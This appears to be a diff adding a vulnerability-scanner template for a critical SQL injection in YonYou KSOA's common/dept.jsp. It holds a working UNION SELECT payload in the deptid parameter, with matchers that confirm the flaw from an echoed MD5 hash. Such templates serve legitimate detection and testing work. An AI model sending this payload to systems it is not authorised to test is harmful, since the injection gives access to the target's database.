@@ -1,0 +1,24 @@
+id: yonyou-ksoa-dept-sqli
+info:
+  name: YonYou KSOA common/dept.jsp - SQL injection
+  severity: critical
+  tags:
+  - yonyou
+  - oa
+  - sqli
+  - ksoa
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/common/dept.jsp?deptid=1''+UNION+ALL+SELECT+60%2Csys.fn_sqlvarbasetostr(HASHBYTES(''MD5''%2C''{{num}}''))--+'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - 0x{{md5({{num}})}}
+  - type: status
+    status:
+    - 200
